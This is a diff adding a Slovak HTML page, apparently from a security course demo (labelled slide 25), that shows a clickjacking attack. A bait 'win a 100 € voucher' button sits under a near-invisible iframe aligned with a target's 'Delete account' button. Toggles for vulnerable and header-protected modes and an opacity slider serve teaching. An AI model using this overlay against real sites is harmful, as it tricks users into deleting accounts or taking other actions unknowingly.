@@ -1,0 +1,93 @@
+<!DOCTYPE html>
+<html lang="sk">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1">
+    <title>Súťaž – stránka útočníka</title>
+    <link rel="stylesheet" href="attacker.css">
+    <style>
+        .stage {
+            position: relative;
+            width: 420px;
+            height: 220px;
+        }
+
+        .bait {
+            position: absolute;
+            inset: 0;
+            padding: 16px;
+            background: #fff;
+            border: 2px dashed #e65100;
+            border-radius: 8px;
+        }
+
+        .bait .btn {
+            position: absolute;
+            /* tlačidlo útočníka je presne pod tlačidlom „Zmazať účet“ v iframe */
+            left: 16px;
+            top: 88px;
+            padding: .5rem 1rem;
+            font-size: 1.25rem;
+            line-height: 1.5;
+        }
+
+        iframe {
+            position: absolute;
+            inset: 0;
+            width: 420px;
+            height: 220px;
+            border: 0;
+            opacity: 0.0001;
+            z-index: 2;
+        }
+    </style>
+</head>
+<body>
+<div class="banner">☠ Ukážka – stránka útočníka (clickjacking, slajd 25)</div>
+<main>
+    <h1>🎁 Súťaž o poukážku 100 €</h1>
+    <p class="config">
+        Cieľ: <input id="target" size="40">
+        režim <select id="mode">
+            <option value="vuln">bez hlavičiek (zraniteľná)</option>
+            <option value="safe">s hlavičkami (bezpečná)</option>
+        </select><br>
+        Priehľadnosť iframe: <input type="range" id="opacity" min="0" max="100" value="0"> <span id="opacity-val">0 %</span>
+    </p>
+    <div class="stage">
+        <div class="bait">
+            <h2>Stačí kliknúť!</h2>
+            <p>Zapojte sa do súťaže jedným kliknutím.</p>
+            <button class="btn">Chcem vyhrať</button>
+        </div>
+        <iframe id="frame" title="cieľ"></iframe>
+    </div>
+    <p><small>Posuňte priehľadnosť, aby ste videli, čo je v skutočnosti pod tlačidlom. V bezpečnom režime
+        prehliadač stránku do iframe nevloží (v konzole: „Refused to display … in a frame“).</small></p>
+</main>
+<script>
+    const params = new URLSearchParams(location.search);
+    const target = document.getElementById('target');
+    const mode = document.getElementById('mode');
+    const frame = document.getElementById('frame');
+    const opacity = document.getElementById('opacity');
+    target.value = params.get('target') || 'http://localhost/';
+    mode.value = params.get('mode') === 'safe' ? 'safe' : 'vuln';
+
+    function load() {
+        frame.src = target.value.replace(/\/?$/, '/') + '?c=headers&a=target&mode=' + mode.value;
+    }
+
+    function setOpacity() {
+        frame.style.opacity = Math.max(opacity.value / 100, 0.0001);
+        document.getElementById('opacity-val').textContent = opacity.value + ' %';
+    }
+
+    target.addEventListener('change', load);
+    mode.addEventListener('change', load);
+    opacity.addEventListener('input', setOpacity);
+    load();
+    setOpacity();
+</script>
+</body>
+</html>
